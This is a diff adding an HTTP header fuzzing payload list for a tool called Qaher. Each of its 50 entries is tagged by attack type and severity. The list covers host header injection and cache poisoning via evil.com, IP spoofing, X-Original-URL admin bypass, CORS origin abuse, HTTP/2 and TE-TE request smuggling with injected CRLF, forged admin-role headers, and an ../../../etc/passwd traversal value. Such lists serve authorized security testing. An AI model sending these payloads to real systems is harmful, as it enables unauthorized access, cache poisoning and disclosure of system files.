@@ -1,0 +1,76 @@
+# ======================================================
+# HTTP Header Fuzzing - Security Header Testing & Manipulation
+# Description: Request/response header fuzzing, cache poisoning, host injection, CORS, H2 smuggling
+# Count: 50 payloads
+# Usage: qaher -target URL -payload payloads/headers.txt -type headers
+# Author: Qaher (قاهر) - Al-Wahsh-Lab | Palestine
+# ======================================================
+# Format: header: value|type|vector|severity
+
+# ========== Host Header Injection (5) ==========
+Host: evil.com|host_injection|cache_poison|critical
+Host: 127.0.0.1|host_injection|localhost|high
+Host: 0.0.0.0|host_injection|all_interfaces|high
+X-Forwarded-Host: evil.com|host_injection|x_forwarded|critical
+X-Host: evil.com|host_injection|x_host|critical
+
+# ========== IP Spoofing (5) ==========
+X-Forwarded-For: 127.0.0.1|ip_spoof|loopback|high
+X-Forwarded-For: 10.0.0.1|ip_spoof|internal|high
+X-Real-IP: 127.0.0.1|ip_spoof|real_ip|high
+X-Originating-IP: 127.0.0.1|ip_spoof|originating|high
+Client-IP: 127.0.0.1|ip_spoof|client_ip|high
+
+# ========== Cache Poisoning (5) ==========
+X-Forwarded-Scheme: http|cache|scheme|high
+X-Forwarded-Port: 443|cache|port|medium
+X-Original-URL: /admin|cache|original_url|critical
+X-Rewrite-URL: /admin|cache|rewrite|critical
+X-HTTP-Method-Override: PUT|cache|method_override|high
+
+# ========== CORS Headers (5) ==========
+Origin: https://evil.com|cors|origin_test|high
+Access-Control-Request-Method: PUT|cors|preflight|high
+Access-Control-Request-Headers: X-Custom-Header|cors|custom_headers|high
+Origin: null|cors|null_origin|high
+Origin: https://target.com.evil.com|cors|subdomain|high
+
+# ========== Content-Type Manipulation (5) ==========
+Content-Type: application/x-www-form-urlencoded|content_type|url_encoded|medium
+Content-Type: application/json|content_type|json|medium
+Content-Type: application/xml|content_type|xml|medium
+Content-Type: multipart/form-data; boundary=----WebKitFormBoundary|content_type|multipart|medium
+Content-Type: text/plain|content_type|plain|low
+
+# ========== Security Headers Check (5) ==========
+X-XSS-Protection: 0|security|xss_protection|medium
+X-Content-Type-Options: nosniff|security|content_type|low
+Strict-Transport-Security: max-age=0|security|hsts|medium
+X-Frame-Options: ALLOW-FROM https://evil.com|security|clickjack|high
+Content-Security-Policy: default-src 'self' 'unsafe-inline' 'unsafe-eval'|security|csp|high
+
+# ========== HTTP/2 Smuggling (5) ==========
+:method: CONNECT|h2_smuggle|connect|critical
+:path: /admin HTTP/1.1\r\nHost: evil.com\r\n\r\n|h2_smuggle|path_inject|critical
+:scheme: https|h2_smuggle|scheme|medium
+:authority: evil.com|h2_smuggle|authority|critical
+Transfer-Encoding: chunked\r\nTransfer-Encoding: identity|h2_smuggle|te_te|critical
+
+# ========== Protocol Manipulation (5) ==========
+Upgrade: h2c|protocol|h2c_upgrade|high
+Connection: Upgrade, HTTP2-Settings|protocol|http2_settings|high
+HTTP2-Settings: AAMAAABkAARAAAAAAAIAAAAA|protocol|settings|high
+Expect: 100-continue|protocol|expect|low
+Range: bytes=0-,-1|protocol|range_bypass|high
+
+# ========== Additional (10) ==========
+X-Debug: true|debug|debug_flag|high
+X-Admin: true|debug|admin_flag|critical
+X-Roles: admin|debug|role_header|critical
+X-Override-URL: /api/v1/admin|debug|url_override|critical
+X-Original-URL: /admin/console|debug|console_access|critical
+X-Cache: Bypass|cache|bypass|medium
+X-Backend: localhost|internal|backend|high
+X-Request-ID: ../../../etc/passwd|injection|path_traversal|high
+Referer: https://evil.com|referer|spoof|medium
+User-Agent: Mozilla/5.0 (compatible; Googlebot/2.1; +http://www.google.com/bot.html)|ua|googlebot|low
